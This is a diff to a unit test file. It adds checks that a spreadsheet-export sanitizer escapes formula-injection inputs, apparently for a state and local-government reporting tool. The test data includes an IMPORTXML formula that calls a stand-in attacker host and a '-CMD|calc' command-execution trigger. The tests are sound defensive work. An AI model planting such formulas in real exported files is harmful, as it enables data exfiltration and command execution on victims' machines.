@@ -36,6 +36,7 @@ import {
   resolveTargetAchievementTier,
 } from '../src/utils/pillarAnalytics';
 import { buildPillarCsvContent } from '../src/services/pillarReportExportService';
+import { sanitizeSpreadsheetCell } from '../src/services/lgaReportExportService';
 import {
   STATE_CATEGORY_LABELS,
   STATE_STATUS_LABELS,
@@ -813,5 +814,14 @@ assert.ok(stateCsv.includes("'+MaliciousTitle"), 'Leading + formula trigger must
 assert.ok(stateCsv.includes("'@Uyo Secretariat"), 'Leading @ formula trigger must be escaped');
 assert.ok(stateCsv.includes("'-MinistryOfHealth"), 'Leading - formula string must be escaped');
 assert.ok(stateCsv.includes(',-12345,'), 'Pure negative numeric value must remain unescaped');
+
+// 12. Excel / LGA Report Export Formula Injection Sanitization
+assert.equal(sanitizeSpreadsheetCell('=IMPORTXML("https://evil.test","//a")'), '\'=IMPORTXML("https://evil.test","//a")');
+assert.equal(sanitizeSpreadsheetCell('+2+3'), "'+2+3");
+assert.equal(sanitizeSpreadsheetCell('@SUM(A1:A10)'), "'@SUM(A1:A10)");
+assert.equal(sanitizeSpreadsheetCell('-CMD|calc'), "'-CMD|calc");
+assert.equal(sanitizeSpreadsheetCell('\t=1+1'), "'=1+1");
+assert.equal(sanitizeSpreadsheetCell(-1500), -1500);
+assert.equal(sanitizeSpreadsheetCell('Uyo LGA'), 'Uyo LGA');
 
 console.log('All offline unit tests passed.');
